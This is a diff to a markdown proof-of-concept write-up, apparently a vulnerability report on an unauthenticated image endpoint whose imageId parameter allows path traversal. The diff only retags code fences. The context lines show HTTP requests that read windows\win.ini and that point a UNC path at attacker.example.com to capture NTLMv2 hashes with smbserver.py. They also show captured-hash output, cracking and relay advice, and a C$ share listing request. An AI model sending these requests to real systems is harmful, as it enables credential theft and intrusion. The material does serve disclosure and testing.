@@ -23,7 +23,7 @@ Both chains zero-auth, same param. Java on Windows handles UNC paths natively.
 - App on Windows (UNC requires Windows/NTLM)
 - Normal request returns binary asset, HTTP 200
 
-```
+```http
 GET /app/cheetahImages?imageId=_imagePromptLoginPwd HTTP/1.1
 Host: target.example.com:8443
 
@@ -35,7 +35,7 @@ Content-Type: image/png
 
 ## Variant 1: Local File Read via ../
 
-```
+```http
 GET /app/cheetahImages?imageId=..\..\..\..\windows\win.ini HTTP/1.1
 Host: target.example.com:8443
 
@@ -65,7 +65,7 @@ smbserver.py -smb2support share /tmp/share
 
 **Step 2:** Send UNC path:
 
-```
+```http
 GET /app/cheetahImages?imageId=\\attacker.example.com\share HTTP/1.1
 Host: target.example.com:8443
 
@@ -78,7 +78,7 @@ regardless.
 
 **Step 3:** Captured hash:
 
-```
+```text
 [*] Incoming connection (10.10.10.10,63428)
 [*] User DOMAIN\serviceaccount authenticated
 [*] serviceaccount::DOMAIN:aaaaaaaaaaaaaaaa:6...5:01...00
@@ -88,7 +88,7 @@ NTLMv2 hash → crack offline (hashcat mode 5600) or relay (`ntlmrelayx.py`).
 
 UNC directory listing also possible:
 
-```
+```http
 GET /app/cheetahImages?imageId=\\attacker.example.com\C$\ HTTP/1.1
 ```
 
